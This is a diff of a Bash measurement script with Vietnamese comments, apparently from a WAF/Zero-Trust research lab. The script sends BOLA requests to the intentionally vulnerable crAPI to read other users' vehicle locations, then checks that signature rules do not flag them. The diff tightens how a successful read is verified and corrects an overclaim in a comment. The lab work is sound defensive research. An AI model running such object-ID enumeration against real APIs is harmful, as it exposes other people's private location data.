@@ -7,8 +7,9 @@
 #     browser) truy cập ĐỐI TƯỢNG của người khác: GET /identity/api/v2/vehicle/{id}/location.
 #   - Request KHÔNG chứa payload injection nào → chữ ký CRS/ModSecurity KHÔNG
 #     bắt được gì. Đây chính là luận điểm: phương pháp dựa-trên-chữ-ký mù với
-#     lớp tấn công vượt quyền; lớp Zero-Trust (mТLS + service_acl + RBAC + OPA)
-#     và mô hình ML (Giai đoạn C) mới là phần xử lý được.
+#     lớp tấn công vượt quyền trong phép đo này. Chặn BOLA cần kiểm quyền
+#     trên object; mTLS/service ACL/RBAC hiện tại không thay thế kiểm đó.
+#     ML là lớp phát hiện bổ sung, không phải bằng chứng quyền truy cập.
 #
 # NGHIỆM THU của script này:
 #   1. Các request BOLA đi tới được ứng dụng (không bị chặn ở TLS/biên) — đúng
@@ -124,13 +125,18 @@ for u in "${TARGETS[@]}"; do
   _i=$((_i + 1))
   [[ $_i -gt 1 ]] && crapi_pace_sleep "$_i" "$_n"   # §B1: nhịp thật giữa các request
   path="/identity/api/v2/vehicle/${u}/location"
-  body="$(crapi_call_body "$J" GET "$path")"
+  body="$(crapi_call_body "$J" GET "$path")" || fail "transport BOLA thất bại; không tính response chưa hoàn tất"
   code="${body##*$'\n'}"; owner="$(printf '%s' "${body%$'\n'*}" | python3 -c 'import json,sys
 try: print(json.load(sys.stdin).get("email",""))
 except Exception: print("")')"
   printf '  GET %-58s -> %s  chủ xe=%s\n' "$path" "$code" "${owner:-?}"
   # BOLA THÀNH CÔNG = 200 + đọc được dữ liệu của NGƯỜI KHÁC
-  [[ "$code" == "200" && -n "$owner" && "$owner" != "$ATTACKER_EMAIL" ]] && reached=$((reached + 1))
+  if printf '%s' "${body%$'\n'*}" | python3 "$HERE/crapi_bola_truth.py" \
+      "$code" "$u" "${_seen_map[$u]}" "$ATTACKER_EMAIL"; then
+    reached=$((reached + 1))
+  else
+    fail "response không xác minh được đúng xe/chủ xe/vị trí: $u (HTTP $code)"
+  fi
 done
 # Vài endpoint rò rỉ đối tượng khác của crAPI (mass-assignment / object exposure)
 for path in \
@@ -145,7 +151,7 @@ done
 # quả KỲ VỌNG (0 CRS hit), nên phải sửa trước khi trích số đối chứng (đóng sổ 2026-10-04).
 T1="$(( $(date +%s) + 1 ))"
 
-[[ $reached -ge 1 ]] || fail "không vụ BOLA nào THÀNH CÔNG (200 + dữ liệu của người khác) — không có gì để đo đối chứng"
+[[ $reached -eq ${#TARGETS[@]} && $reached -gt 0 ]] || fail "không vụ BOLA nào THÀNH CÔNG (200 + dữ liệu của người khác) — không có gì để đo đối chứng"
 log "BOLA thành công $reached/${#TARGETS[@]}: đọc được vị trí xe của người khác — ZTA không vá lỗ hổng app (đúng chủ đích)"
 
 sleep 4   # đợi Promtail batchwait(1s) + ingest Loki trước khi truy vấn — [T0,T1] giữ nguyên, không dịch theo sleep này
